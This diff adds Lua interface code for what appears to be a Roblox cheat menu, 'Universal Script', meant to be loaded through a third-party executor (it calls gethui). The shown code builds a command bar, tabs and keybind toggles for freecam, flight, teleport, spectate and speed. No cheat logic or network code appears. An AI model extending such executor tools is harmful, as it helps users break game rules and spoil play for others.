+	closePillBtn.AnchorPoint = Vector2.new(1, 0.5)
+	closePillBtn.Position = UDim2.new(1, -14, 0.5, 0)
+	closePillBtn.BackgroundColor3 = Color3.fromRGB(68, 72, 82)
+	closePillBtn.TextColor3 = Color3.fromRGB(18, 20, 24)
+	closePillBtn.Font = Enum.Font.GothamBlack
+	closePillBtn.TextSize = 13
+	closePillBtn.Text = "×"
+	closePillBtn.Parent = inputPill
+	addCorner(closePillBtn, 12)
+
+	local resultsCard = Instance.new("Frame")
+	resultsCard.Size = UDim2.new(1, 0, 0, 0)
+	resultsCard.AutomaticSize = Enum.AutomaticSize.Y
+	resultsCard.Position = UDim2.new(0, 0, 0, 56)
+	resultsCard.BackgroundColor3 = Color3.fromRGB(15, 17, 21)
+	resultsCard.BackgroundTransparency = 0.12
+	resultsCard.BorderSizePixel = 0
+	resultsCard.Parent = holder
+	addCorner(resultsCard, 18)
+	addStroke(resultsCard, Color3.fromRGB(45, 50, 62), 1)
+
+	local resPad = Instance.new("UIPadding")
+	resPad.PaddingTop = UDim.new(0, 10)
+	resPad.PaddingBottom = UDim.new(0, 10)
+	resPad.PaddingLeft = UDim.new(0, 12)
+	resPad.PaddingRight = UDim.new(0, 12)
+	resPad.Parent = resultsCard
+
+	local resLayout = Instance.new("UIListLayout")
+	resLayout.FillDirection = Enum.FillDirection.Vertical
+	resLayout.SortOrder = Enum.SortOrder.LayoutOrder
+	resLayout.Padding = UDim.new(0, 6)
+	resLayout.Parent = resultsCard
+
+	local headerBar = Instance.new("Frame")
+	headerBar.LayoutOrder = 0
+	headerBar.Size = UDim2.new(1, 0, 0, 18)
+	headerBar.BackgroundTransparency = 1
+	headerBar.Parent = resultsCard
+
+	local cmdHeaderLbl = Instance.new("TextLabel")
+	cmdHeaderLbl.Size = UDim2.new(0.5, 0, 1, 0)
+	cmdHeaderLbl.BackgroundTransparency = 1
+	cmdHeaderLbl.Text = "Commands"
+	cmdHeaderLbl.TextColor3 = Color3.fromRGB(175, 182, 196)
+	cmdHeaderLbl.Font = Enum.Font.GothamBold
+	cmdHeaderLbl.TextSize = 11
+	cmdHeaderLbl.TextXAlignment = Enum.TextXAlignment.Left
+	cmdHeaderLbl.Parent = headerBar
+
+	local matchesCountLbl = Instance.new("TextLabel")
+	matchesCountLbl.Size = UDim2.new(0.5, 0, 1, 0)
+	matchesCountLbl.Position = UDim2.new(0.5, 0, 0, 0)
+	matchesCountLbl.BackgroundTransparency = 1
+	matchesCountLbl.Text = "0 matches"
+	matchesCountLbl.TextColor3 = Color3.fromRGB(125, 132, 146)
+	matchesCountLbl.Font = Enum.Font.GothamMedium
+	matchesCountLbl.TextSize = 11
+	matchesCountLbl.TextXAlignment = Enum.TextXAlignment.Right
+	matchesCountLbl.Parent = headerBar
+
+	local listScroll = Instance.new("ScrollingFrame")
+	listScroll.LayoutOrder = 1
+	listScroll.Size = UDim2.new(1, 0, 0, 175)
+	listScroll.BackgroundTransparency = 1
+	listScroll.BorderSizePixel = 0
+	listScroll.ScrollBarThickness = 2
+	listScroll.ScrollBarImageColor3 = THEME.AccentBar
+	listScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
+	listScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+	listScroll.Parent = resultsCard
+
+	local listLayout = Instance.new("UIListLayout")
+	listLayout.FillDirection = Enum.FillDirection.Vertical
+	listLayout.SortOrder = Enum.SortOrder.LayoutOrder
+	listLayout.Padding = UDim.new(0, 5)
+	listLayout.Parent = listScroll
+
+	local function rebuildCommandMatches()
+		for _, child in ipairs(listScroll:GetChildren()) do
+			if child:IsA("GuiObject") then
+				child:Destroy()
+			end
+		end
+
+		local matches = getMatchedCommands(cmdInput.Text)
+		matchesCountLbl.Text = tostring(#matches) .. (#matches == 1 and " match" or " matches")
+
+		if #matches == 0 then
+			listScroll.Size = UDim2.new(1, 0, 0, 32)
+			local emptyLbl = Instance.new("TextLabel")
+			emptyLbl.Size = UDim2.new(1, 0, 0, 28)
+			emptyLbl.BackgroundTransparency = 1
+			emptyLbl.Text = "No matching command found"
+			emptyLbl.TextColor3 = THEME.TextSub
+			emptyLbl.Font = Enum.Font.Gotham
+			emptyLbl.TextSize = 12
+			emptyLbl.Parent = listScroll
+			return
+		end
+
+		local visibleRows = math.min(#matches, 3)
+		listScroll.Size = UDim2.new(1, 0, 0, visibleRows * 52 + (visibleRows - 1) * 5)
+
+		for idx, item in ipairs(matches) do
+			local rowBtn = Instance.new("TextButton")
+			rowBtn.LayoutOrder = idx
+			rowBtn.Size = UDim2.new(1, 0, 0, 52)
+			rowBtn.BackgroundColor3 = Color3.fromRGB(26, 29, 35)
+			rowBtn.BackgroundTransparency = 0.25
+			rowBtn.Text = ""
+			rowBtn.AutoButtonColor = false
+			rowBtn.Parent = listScroll
+			addCorner(rowBtn, 12)
+			addStroke(rowBtn, Color3.fromRGB(48, 53, 64), 1)
+
+			local iconBox = Instance.new("Frame")
+			iconBox.Size = UDim2.new(0, 32, 0, 32)
+			iconBox.Position = UDim2.new(0, 10, 0.5, -16)
+			iconBox.BackgroundColor3 = Color3.fromRGB(36, 40, 48)
+			iconBox.BorderSizePixel = 0
+			iconBox.Parent = rowBtn
+			addCorner(iconBox, 8)
+
+			local iconBadge = Instance.new("Frame")
+			iconBadge.Size = UDim2.new(0, 18, 0, 18)
+			iconBadge.Position = UDim2.new(0.5, -9, 0.5, -9)
+			iconBadge.BackgroundColor3 = Color3.fromRGB(230, 234, 240)
+			iconBadge.BorderSizePixel = 0
+			iconBadge.Parent = iconBox
+			addCorner(iconBadge, 9)
+
+			local iconArr = Instance.new("TextLabel")
+			iconArr.Size = UDim2.new(1, 0, 1, 0)
+			iconArr.BackgroundTransparency = 1
+			iconArr.Text = "→"
+			iconArr.TextColor3 = Color3.fromRGB(20, 22, 28)
+			iconArr.Font = Enum.Font.GothamBlack
+			iconArr.TextSize = 11
+			iconArr.Parent = iconBadge
+
+			local titleLbl = Instance.new("TextLabel")
+			titleLbl.Size = UDim2.new(1, -112, 0, 18)
+			titleLbl.Position = UDim2.new(0, 52, 0, 8)
+			titleLbl.BackgroundTransparency = 1
+			titleLbl.RichText = true
+			if #item.Cmd.arg > 0 then
+				titleLbl.Text = string.format(
+					"<b>%s</b>  <font color='#848C9C'>%s</font>",
+					item.DisplayWord,
+					item.Cmd.arg
+				)
+			else
+				titleLbl.Text = string.format("<b>%s</b>", item.DisplayWord)
+			end
+			titleLbl.TextColor3 = THEME.TextMain
+			titleLbl.Font = Enum.Font.Gotham
+			titleLbl.TextSize = 13
+			titleLbl.TextXAlignment = Enum.TextXAlignment.Left
+			titleLbl.Parent = rowBtn
+
+			local descLbl = Instance.new("TextLabel")
+			descLbl.Size = UDim2.new(1, -112, 0, 15)
+			descLbl.Position = UDim2.new(0, 52, 0, 28)
+			descLbl.BackgroundTransparency = 1
+			descLbl.Text = item.Cmd.desc
+			descLbl.TextColor3 = Color3.fromRGB(130, 137, 152)
+			descLbl.Font = Enum.Font.Gotham
+			descLbl.TextSize = 11
+			descLbl.TextXAlignment = Enum.TextXAlignment.Left
+			descLbl.Parent = rowBtn
+
+			local enterBtn = Instance.new("TextButton")
+			enterBtn.Size = UDim2.new(0, 48, 0, 24)
+			enterBtn.AnchorPoint = Vector2.new(1, 0.5)
+			enterBtn.Position = UDim2.new(1, -10, 0.5, 0)
+			enterBtn.BackgroundColor3 = Color3.fromRGB(52, 56, 66)
+			enterBtn.TextColor3 = Color3.fromRGB(235, 239, 245)
+			enterBtn.Font = Enum.Font.GothamBold
+			enterBtn.TextSize = 11
+			enterBtn.Text = "Enter"
+			enterBtn.Parent = rowBtn
+			addCorner(enterBtn, 7)
+
+			local function runThisCommand()
+				local typed = (cmdInput.Text or ""):gsub("^%s+", "")
+				local _, typedArg = typed:match("^(%S+)%s*(.*)$")
+				if item.Cmd.hasPlayerTarget and (not typedArg or typedArg == "") then
+					cmdInput.Text = item.DisplayWord .. " "
+					cmdInput.CursorPosition = #cmdInput.Text + 1
+					cmdInput:CaptureFocus()
+				else
+					executeCommandText(typed ~= "" and typed or item.DisplayWord)
+					setCommandBarOpen(false)
+				end
+			end
+
+			rowBtn.MouseButton1Click:Connect(runThisCommand)
+			enterBtn.MouseButton1Click:Connect(runThisCommand)
+		end
+	end
+
+	cmdInput:GetPropertyChangedSignal("Text"):Connect(rebuildCommandMatches)
+
+	cmdInput.FocusLost:Connect(function(enterPressed)
+		if enterPressed then
+			executeCommandText(cmdInput.Text)
+			setCommandBarOpen(false)
+		end
+	end)
+
+	closePillBtn.MouseButton1Click:Connect(function()
+		setCommandBarOpen(false)
+	end)
+
+	setCommandBarOpen = function(state)
+		isCommandBarOpen = state
+		cmdGui.Enabled = state
+		if state then
+			cmdInput.Text = ""
+			rebuildCommandMatches()
+			task.spawn(function()
+				task.wait()
+				if isCommandBarOpen and cmdInput then
+					cmdInput:CaptureFocus()
+					cmdInput.Text = ""
+				end
+			end)
+		else
+			pcall(function()
+				cmdInput:ReleaseFocus()
+			end)
+		end
+	end
+
+	rebuildCommandMatches()
+end
+
+local function createGUI()
+	local parentGui = player:FindFirstChildOfClass("PlayerGui")
+	pcall(function()
+		if gethui then
+			parentGui = gethui()
+		end
+	end)
+
+	local existing = parentGui and parentGui:FindFirstChild("ExecutorUtilityPanelGui")
+	if existing then
+		existing:Destroy()
+	end
+
+	createCommandBarGUI(parentGui)
+
+	local screenGui = Instance.new("ScreenGui")
+	screenGui.Name = "ExecutorUtilityPanelGui"
+	screenGui.ResetOnSpawn = false
+	screenGui.IgnoreGuiInset = true
+	screenGui.DisplayOrder = 999999
+	screenGui.Enabled = true
+	screenGui.Parent = parentGui
+	UIRefs.ScreenGui = screenGui
+
+	local logoBtn = Instance.new("TextButton")
+	logoBtn.Name = "FloatingLogoButton"
+	logoBtn.Size = UDim2.new(0, 48, 0, 48)
+	logoBtn.Position = UDim2.new(0, 22, 0.5, -24)
+	logoBtn.BackgroundColor3 = THEME.SidebarBg
+	logoBtn.BackgroundTransparency = 0.12
+	logoBtn.Text = ""
+	logoBtn.AutoButtonColor = false
+	logoBtn.Visible = isMinimized
+	logoBtn.Parent = screenGui
+	UIRefs.FloatingLogo = logoBtn
+	addCorner(logoBtn, 24)
+	addStroke(logoBtn, THEME.AccentBar, 1.5)
+
+	local logoInnerRing = Instance.new("Frame")
+	logoInnerRing.Size = UDim2.new(1, -8, 1, -8)
+	logoInnerRing.Position = UDim2.new(0, 4, 0, 4)
+	logoInnerRing.BackgroundColor3 = THEME.TabActiveBg
+	logoInnerRing.BackgroundTransparency = 0.25
+	logoInnerRing.BorderSizePixel = 0
+	logoInnerRing.Parent = logoBtn
+	addCorner(logoInnerRing, 20)
+
+	local logoText = Instance.new("TextLabel")
+	logoText.Size = UDim2.new(1, 0, 0, 20)
+	logoText.Position = UDim2.new(0, 0, 0, 7)
+	logoText.BackgroundTransparency = 1
+	logoText.Text = "US"
+	logoText.TextColor3 = THEME.TextMain
+	logoText.Font = Enum.Font.GothamBlack
+	logoText.TextSize = 15
+	logoText.Parent = logoInnerRing
+
+	local logoSub = Instance.new("TextLabel")
+	logoSub.Size = UDim2.new(1, 0, 0, 10)
+	logoSub.Position = UDim2.new(0, 0, 0, 24)
+	logoSub.BackgroundTransparency = 1
+	logoSub.Text = "kins"
+	logoSub.TextColor3 = THEME.AccentBar
+	logoSub.Font = Enum.Font.GothamBold
+	logoSub.TextSize = 8
+	logoSub.Parent = logoInnerRing
+
+	makeDraggableLogo(logoBtn, function()
+		setMinimizedToLogo(false)
+	end)
+
+	local window = Instance.new("Frame")
+	window.Size = UDim2.new(0, 685, 0, 455)
+	window.AnchorPoint = Vector2.new(0.5, 0.5)
+	window.Position = UDim2.fromScale(0.5, 0.5)
+	window.BackgroundColor3 = THEME.WindowBg
+	window.BorderSizePixel = 0
+	window.ClipsDescendants = true
+	window.Active = true
+	window.Draggable = true
+	window.Visible = not isMinimized
+	window.Parent = screenGui
+	UIRefs.MainFrame = window
+	addCorner(window, 14)
+	addStroke(window, THEME.Stroke, 1)
+	registerTransparent(window, 1.0)
+
+	local sidebar = Instance.new("Frame")
+	sidebar.Size = UDim2.new(0, 175, 1, 0)
+	sidebar.BackgroundColor3 = THEME.SidebarBg
+	sidebar.BorderSizePixel = 0
+	sidebar.Parent = window
+	UIRefs.Sidebar = sidebar
+	registerTransparent(sidebar, 0.88)
+
+	local sideDivider = Instance.new("Frame")
+	sideDivider.Size = UDim2.new(0, 1, 1, 0)
+	sideDivider.Position = UDim2.new(1, -1, 0, 0)
+	sideDivider.BackgroundColor3 = THEME.Stroke
+	sideDivider.BorderSizePixel = 0
+	sideDivider.Parent = sidebar
+
+	local brandTitle = Instance.new("TextLabel")
+	brandTitle.Size = UDim2.new(1, -24, 0, 22)
+	brandTitle.Position = UDim2.new(0, 14, 0, 16)
+	brandTitle.BackgroundTransparency = 1
+	brandTitle.Text = "Universal Script"
+	brandTitle.TextColor3 = THEME.TextMain
+	brandTitle.Font = Enum.Font.GothamBlack
+	brandTitle.TextSize = 16
+	brandTitle.TextXAlignment = Enum.TextXAlignment.Left
+	brandTitle.Parent = sidebar
+
+	local brandBy = Instance.new("TextLabel")
+	brandBy.Size = UDim2.new(1, -24, 0, 14)
+	brandBy.Position = UDim2.new(0, 14, 0, 38)
+	brandBy.BackgroundTransparency = 1
+	brandBy.Text = "by: kins"
+	brandBy.TextColor3 = THEME.AccentBar
+	brandBy.Font = Enum.Font.GothamBold
+	brandBy.TextSize = 11
+	brandBy.TextXAlignment = Enum.TextXAlignment.Left
+	brandBy.Parent = sidebar
+
+	local navHolder = Instance.new("Frame")
+	navHolder.Size = UDim2.new(1, -20, 0, 275)
+	navHolder.Position = UDim2.new(0, 10, 0, 68)
+	navHolder.BackgroundTransparency = 1
+	navHolder.Parent = sidebar
+
+	local navLayout = Instance.new("UIListLayout")
+	navLayout.FillDirection = Enum.FillDirection.Vertical
+	navLayout.SortOrder = Enum.SortOrder.LayoutOrder
+	navLayout.Padding = UDim.new(0, 4)
+	navLayout.Parent = navHolder
+
+	local navOrder = 0
+	local function addNavSection(titleText)
+		navOrder += 1
+		local sec = Instance.new("TextLabel")
+		sec.LayoutOrder = navOrder
+		sec.Size = UDim2.new(1, 0, 0, 18)
+		sec.BackgroundTransparency = 1
+		sec.Text = "   " .. titleText
+		sec.TextColor3 = THEME.TextSection
+		sec.Font = Enum.Font.GothamBold
+		sec.TextSize = 10
+		sec.TextXAlignment = Enum.TextXAlignment.Left
+		sec.Parent = navHolder
+	end
+
+	local function addNavTab(tabKey, iconGlyph)
+		navOrder += 1
+		local btn = Instance.new("TextButton")
+		btn.LayoutOrder = navOrder
+		btn.Size = UDim2.new(1, 0, 0, 30)
+		btn.BackgroundColor3 = THEME.SidebarBg
+		btn.BackgroundTransparency = 1
+		btn.Text = ""
+		btn.Parent = navHolder
+		addCorner(btn, 8)
+
+		local icon = Instance.new("TextLabel")
+		icon.Size = UDim2.new(0, 22, 1, 0)
+		icon.Position = UDim2.new(0, 10, 0, 0)
+		icon.BackgroundTransparency = 1
+		icon.Text = iconGlyph
+		icon.TextColor3 = THEME.TextSub
+		icon.Font = Enum.Font.GothamBold
+		icon.TextSize = 13
+		icon.Parent = btn
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size = UDim2.new(1, -38, 1, 0)
+		lbl.Position = UDim2.new(0, 34, 0, 0)
+		lbl.BackgroundTransparency = 1
+		lbl.Text = tabKey
+		lbl.TextColor3 = THEME.TextSub
+		lbl.Font = Enum.Font.GothamMedium
+		lbl.TextSize = 12
+		lbl.TextXAlignment = Enum.TextXAlignment.Left
+		lbl.Parent = btn
+
+		btn.MouseButton1Click:Connect(function()
+			switchTab(tabKey)
+		end)
+
+		UIRefs.Tabs[tabKey] = {
+			Button = btn,
+			Icon = icon,
+			Label = lbl,
+		}
+	end
+
+	addNavSection("Main")
+	addNavTab("Movement", "⚡")
+	addNavSection("Visuals")
+	addNavTab("Visuals", "◉")
+	addNavSection("System")
+	addNavTab("Utility", "⚙")
+	addNavTab("Info", "ⓘ")
+
+	local profileBox = Instance.new("Frame")
+	profileBox.Size = UDim2.new(1, -20, 0, 44)
+	profileBox.Position = UDim2.new(0, 10, 1, -54)
+	profileBox.BackgroundTransparency = 1
+	profileBox.Parent = sidebar
+
+	local avatarImg = Instance.new("ImageLabel")
+	avatarImg.Size = UDim2.new(0, 32, 0, 32)
+	avatarImg.Position = UDim2.new(0, 2, 0.5, -16)
+	avatarImg.BackgroundColor3 = THEME.PillBg
+	avatarImg.BorderSizePixel = 0
+	avatarImg.Parent = profileBox
+	addCorner(avatarImg, 16)
+	addStroke(avatarImg, THEME.Stroke, 1)
+
+	task.spawn(function()
+		local ok, thumb = pcall(function()
+			return Players:GetUserThumbnailAsync(player.UserId, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size100x100)
+		end)
+		if ok and thumb then
+			avatarImg.Image = thumb
+		end
+	end)
+
+	local dispNameLbl = Instance.new("TextLabel")
+	dispNameLbl.Size = UDim2.new(1, -42, 0, 16)
+	dispNameLbl.Position = UDim2.new(0, 40, 0, 6)
+	dispNameLbl.BackgroundTransparency = 1
+	dispNameLbl.Text = player.DisplayName
+	dispNameLbl.TextColor3 = THEME.TextMain
+	dispNameLbl.Font = Enum.Font.GothamBold
+	dispNameLbl.TextSize = 12
+	dispNameLbl.TextTruncate = Enum.TextTruncate.AtEnd
+	dispNameLbl.TextXAlignment = Enum.TextXAlignment.Left
+	dispNameLbl.Parent = profileBox
+
+	local userNameLbl = Instance.new("TextLabel")
+	userNameLbl.Size = UDim2.new(1, -42, 0, 14)
+	userNameLbl.Position = UDim2.new(0, 40, 0, 22)
+	userNameLbl.BackgroundTransparency = 1
+	userNameLbl.Text = "@" .. player.Name
+	userNameLbl.TextColor3 = THEME.TextSub
+	userNameLbl.Font = Enum.Font.Gotham
+	userNameLbl.TextSize = 10
+	userNameLbl.TextTruncate = Enum.TextTruncate.AtEnd
+	userNameLbl.TextXAlignment = Enum.TextXAlignment.Left
+	userNameLbl.Parent = profileBox
+
+	local rightArea = Instance.new("Frame")
+	rightArea.Size = UDim2.new(1, -175, 1, 0)
+	rightArea.Position = UDim2.new(0, 175, 0, 0)
+	rightArea.BackgroundTransparency = 1
+	rightArea.Parent = window
+
+	local topBar = Instance.new("Frame")
+	topBar.Size = UDim2.new(1, 0, 0, 56)
+	topBar.BackgroundTransparency = 1
+	topBar.Parent = rightArea
+
+	local headerTitle = Instance.new("TextLabel")
+	headerTitle.Size = UDim2.new(0, 160, 0, 20)
+	headerTitle.Position = UDim2.new(0, 18, 0, 12)
+	headerTitle.BackgroundTransparency = 1
+	headerTitle.Text = "Movement"
+	headerTitle.TextColor3 = THEME.TextMain
+	headerTitle.Font = Enum.Font.GothamBold
+	headerTitle.TextSize = 16
+	headerTitle.TextXAlignment = Enum.TextXAlignment.Left
+	headerTitle.Parent = topBar
+	UIRefs.HeaderTitle = headerTitle
+
+	local headerSub = Instance.new("TextLabel")
+	headerSub.Size = UDim2.new(0, 210, 0, 14)
+	headerSub.Position = UDim2.new(0, 18, 0, 33)
+	headerSub.BackgroundTransparency = 1
+	headerSub.Text = "Freecam, flight, teleport, spectate & speed"
+	headerSub.TextColor3 = THEME.TextSub
+	headerSub.Font = Enum.Font.Gotham
+	headerSub.TextSize = 10
+	headerSub.TextTruncate = Enum.TextTruncate.AtEnd
+	headerSub.TextXAlignment = Enum.TextXAlignment.Left
+	headerSub.Parent = topBar
+	UIRefs.HeaderSub = headerSub
+
+	local searchBox = Instance.new("TextBox")
+	searchBox.Size = UDim2.new(0, 126, 0, 26)
+	searchBox.Position = UDim2.new(1, -234, 0.5, -13)
+	searchBox.BackgroundColor3 = THEME.PillBg
+	searchBox.PlaceholderText = "Search all tabs"
+	searchBox.PlaceholderColor3 = THEME.TextSection
+	searchBox.Text = ""
+	searchBox.TextColor3 = THEME.TextMain
+	searchBox.Font = Enum.Font.Gotham
+	searchBox.TextSize = 11
+	searchBox.ClearTextOnFocus = false
+	searchBox.Parent = topBar
+	addCorner(searchBox, 13)
+	addStroke(searchBox, THEME.Stroke, 1)
+	registerTransparent(searchBox, 0.75)
+
+	searchBox:GetPropertyChangedSignal("Text"):Connect(function()
+		applySearchFilter(searchBox.Text)
+	end)
+
+	local cmdOpenBtn = Instance.new("TextButton")
+	cmdOpenBtn.Size = UDim2.new(0, 28, 0, 26)
+	cmdOpenBtn.Position = UDim2.new(1, -100, 0.5, -13)
+	cmdOpenBtn.BackgroundColor3 = THEME.PillBg
+	cmdOpenBtn.TextColor3 = THEME.AccentBar
+	cmdOpenBtn.Font = Enum.Font.GothamBold
+	cmdOpenBtn.TextSize = 11
+	cmdOpenBtn.Text = ">_"
+	cmdOpenBtn.Parent = topBar
+	addCorner(cmdOpenBtn, 13)
+	addStroke(cmdOpenBtn, THEME.Stroke, 1)
+	registerTransparent(cmdOpenBtn, 0.75)
+
+	cmdOpenBtn.MouseButton1Click:Connect(function()
+		setCommandBarOpen(not isCommandBarOpen)
+	end)
+
+	local minBtn = Instance.new("TextButton")
+	minBtn.Size = UDim2.new(0, 26, 0, 26)
+	minBtn.Position = UDim2.new(1, -66, 0.5, -13)
+	minBtn.BackgroundColor3 = THEME.PillBg
+	minBtn.TextColor3 = THEME.TextMain
+	minBtn.Font = Enum.Font.GothamBold
+	minBtn.TextSize = 12
+	minBtn.Text = "—"
+	minBtn.Parent = topBar
+	UIRefs.MinimizeBtn = minBtn
+	addCorner(minBtn, 13)
+	addStroke(minBtn, THEME.Stroke, 1)
+	registerTransparent(minBtn, 0.75)
+
+	minBtn.MouseButton1Click:Connect(function()
+		setMinimizedToLogo(true)
+	end)
+
+	local hideBtn = Instance.new("TextButton")
+	hideBtn.Size = UDim2.new(0, 26, 0, 26)
+	hideBtn.Position = UDim2.new(1, -34, 0.5, -13)
+	hideBtn.BackgroundColor3 = THEME.PillBg
+	hideBtn.TextColor3 = THEME.TextMain
+	hideBtn.Font = Enum.Font.GothamBold
+	hideBtn.TextSize = 12
+	hideBtn.Text = "×"
+	hideBtn.Parent = topBar
+	addCorner(hideBtn, 13)
+	addStroke(hideBtn, THEME.Stroke, 1)
+	registerTransparent(hideBtn, 0.75)
+
+	hideBtn.MouseButton1Click:Connect(function()
+		if IS_MOBILE then
+			setMinimizedToLogo(true)
+		else
+			togglePcHideMenu()
+		end
+	end)
+
+	local bodyArea = Instance.new("Frame")
+	bodyArea.Size = UDim2.new(1, 0, 1, -56)
+	bodyArea.Position = UDim2.new(0, 0, 0, 56)
+	bodyArea.BackgroundTransparency = 1
+	bodyArea.Parent = rightArea
+	UIRefs.BodyArea = bodyArea
+
+	local function createTwoColumnPage(tabName)
+		local page = Instance.new("Frame")
+		page.Name = tabName .. "Page"
+		page.Size = UDim2.new(1, 0, 1, 0)
+		page.BackgroundTransparency = 1
+		page.Visible = false
+		page.Parent = bodyArea
+
+		local pad = Instance.new("UIPadding")
+		pad.PaddingLeft = UDim.new(0, 14)
+		pad.PaddingRight = UDim.new(0, 14)
+		pad.PaddingBottom = UDim.new(0, 14)
+		pad.Parent = page
+
+		local colLeft = Instance.new("ScrollingFrame")
+		colLeft.Size = UDim2.new(0.49, -5, 1, 0)
+		colLeft.BackgroundTransparency = 1
+		colLeft.BorderSizePixel = 0
+		colLeft.ScrollBarThickness = 2
+		colLeft.ScrollBarImageColor3 = THEME.AccentBar
+		colLeft.AutomaticCanvasSize = Enum.AutomaticSize.Y
+		colLeft.CanvasSize = UDim2.new(0, 0, 0, 0)
+		colLeft.Parent = page
+
+		local leftLayout = Instance.new("UIListLayout")
+		leftLayout.FillDirection = Enum.FillDirection.Vertical
+		leftLayout.SortOrder = Enum.SortOrder.LayoutOrder
+		leftLayout.Padding = UDim.new(0, 9)
+		leftLayout.Parent = colLeft
+
+		local colRight = Instance.new("ScrollingFrame")
+		colRight.Size = UDim2.new(0.51, -5, 1, 0)
+		colRight.Position = UDim2.new(0.49, 5, 0, 0)
+		colRight.BackgroundTransparency = 1
+		colRight.BorderSizePixel = 0
+		colRight.ScrollBarThickness = 2
+		colRight.ScrollBarImageColor3 = THEME.AccentBar
+		colRight.AutomaticCanvasSize = Enum.AutomaticSize.Y
+		colRight.CanvasSize = UDim2.new(0, 0, 0, 0)
+		colRight.Parent = page
+
+		local rightLayout = Instance.new("UIListLayout")
+		rightLayout.FillDirection = Enum.FillDirection.Vertical
+		rightLayout.SortOrder = Enum.SortOrder.LayoutOrder
+		rightLayout.Padding = UDim.new(0, 9)
+		rightLayout.Parent = colRight
+
+		UIRefs.Pages[tabName] = page
+		return colLeft, colRight
+	end
+
+	local function createCard(column, order, cardTitle)
+		local card = Instance.new("Frame")
+		card.LayoutOrder = order
+		card.Size = UDim2.new(1, -2, 0, 0)
+		card.AutomaticSize = Enum.AutomaticSize.Y
+		card.BackgroundColor3 = THEME.CardBg
+		card.BorderSizePixel = 0
+		card.Parent = column
+		addCorner(card, 12)
+		addStroke(card, THEME.Stroke, 1)
+		registerTransparent(card, 0.85)
+
+		local pad = Instance.new("UIPadding")
+		pad.PaddingTop = UDim.new(0, 9)
+		pad.PaddingBottom = UDim.new(0, 9)
+		pad.PaddingLeft = UDim.new(0, 11)
+		pad.PaddingRight = UDim.new(0, 11)
+		pad.Parent = card
+
+		local layout = Instance.new("UIListLayout")
+		layout.FillDirection = Enum.FillDirection.Vertical
+		layout.SortOrder = Enum.SortOrder.LayoutOrder
+		layout.Padding = UDim.new(0, 6)
+		layout.Parent = card
+
+		local head = Instance.new("TextLabel")
+		head.LayoutOrder = 0
+		head.Size = UDim2.new(1, 0, 0, 17)
+		head.BackgroundTransparency = 1
+		head.Text = "≡  " .. cardTitle
+		head.TextColor3 = THEME.TextMain
+		head.Font = Enum.Font.GothamBold
+		head.TextSize = 13
+		head.TextXAlignment = Enum.TextXAlignment.Left
+		head.Parent = card
+
+		return card
+	end
+
+	local function registerSearch(tabName, row, keywords)
+		table.insert(UIRefs.SearchableItems, {
+			Tab = tabName,
+			Row = row,
+			Keywords = string.lower(keywords),
+		})
+	end
+
+	local function addToggleSwitchRow(card, tabName, order, labelText, switchKey, actionName, onToggle)
+		local row = Instance.new("Frame")
+		row.LayoutOrder = order
+		row.Size = UDim2.new(1, 0, 0, 23)
+		row.BackgroundTransparency = 1
+		row.Parent = card
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size = UDim2.new(1, -104, 1, 0)
+		lbl.BackgroundTransparency = 1
+		lbl.Text = labelText
+		lbl.TextColor3 = THEME.TextMain
+		lbl.Font = Enum.Font.GothamMedium
+		lbl.TextSize = 12
+		lbl.TextXAlignment = Enum.TextXAlignment.Left
+		lbl.Parent = row
+
+		local track = Instance.new("TextButton")
+		track.Size = UDim2.new(0, 38, 0, 20)
+		track.AnchorPoint = Vector2.new(1, 0.5)
+		track.Position = UDim2.new(1, 0, 0.5, 0)
+		track.BackgroundColor3 = THEME.SwitchOff
+		track.Text = ""
+		track.AutoButtonColor = false
+		track.Parent = row
+		addCorner(track, 10)
+
+		local knob = Instance.new("Frame")
+		knob.Size = UDim2.new(0, 14, 0, 14)
+		knob.AnchorPoint = Vector2.new(0, 0.5)
+		knob.Position = UDim2.new(0, 3, 0.5, 0)
+		knob.BackgroundColor3 = THEME.Knob
+		knob.BorderSizePixel = 0
+		knob.Parent = track
+		addCorner(knob, 7)
+
+		track.MouseButton1Click:Connect(onToggle)
+
+		UIRefs.Switches[switchKey] = {
+			Track = track,
+			Knob = knob,
+		}
+
+		if actionName then
+			local keyPill = Instance.new("TextButton")
+			keyPill.Size = UDim2.new(0, 52, 0, 20)
+			keyPill.AnchorPoint = Vector2.new(1, 0.5)
+			keyPill.Position = UDim2.new(1, -44, 0.5, 0)
+			keyPill.BackgroundColor3 = THEME.PillBg
+			keyPill.TextColor3 = THEME.TextSub
+			keyPill.Font = Enum.Font.GothamMedium
+			keyPill.TextSize = 10
+			keyPill.Text = keyName(Config.Keybinds[actionName])
+			keyPill.Parent = row
+			addCorner(keyPill, 10)
+			addStroke(keyPill, THEME.Stroke, 1)
+
+			keyPill.MouseButton1Click:Connect(function()
+				startKeybindCapture(actionName)
+			end)
+
+			UIRefs.KeyBtns[actionName] = keyPill
+		end
+
+		registerSearch(tabName, row, labelText)
+		return row
+	end
+
+	local function addKeybindOnlyRow(card, tabName, order, labelText, actionName)
+		local row = Instance.new("Frame")
+		row.LayoutOrder = order
+		row.Size = UDim2.new(1, 0, 0, 23)
+		row.BackgroundTransparency = 1
+		row.Parent = card
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size = UDim2.new(1, -66, 1, 0)
+		lbl.BackgroundTransparency = 1
+		lbl.Text = labelText
+		lbl.TextColor3 = THEME.TextMain
+		lbl.Font = Enum.Font.GothamMedium
+		lbl.TextSize = 12
+		lbl.TextXAlignment = Enum.TextXAlignment.Left
+		lbl.Parent = row
+
+		local keyPill = Instance.new("TextButton")
+		keyPill.Size = UDim2.new(0, 56, 0, 20)
+		keyPill.AnchorPoint = Vector2.new(1, 0.5)
+		keyPill.Position = UDim2.new(1, 0, 0.5, 0)
+		keyPill.BackgroundColor3 = THEME.PillBg
+		keyPill.TextColor3 = THEME.TextSub
+		keyPill.Font = Enum.Font.GothamMedium
+		keyPill.TextSize = 10
+		keyPill.Text = keyName(Config.Keybinds[actionName])
+		keyPill.Parent = row
+		addCorner(keyPill, 10)
+		addStroke(keyPill, THEME.Stroke, 1)
+
+		keyPill.MouseButton1Click:Connect(function()
+			startKeybindCapture(actionName)
+		end)
+
+		UIRefs.KeyBtns[actionName] = keyPill
+		registerSearch(tabName, row, labelText)
+		return lbl, keyPill
+	end
+
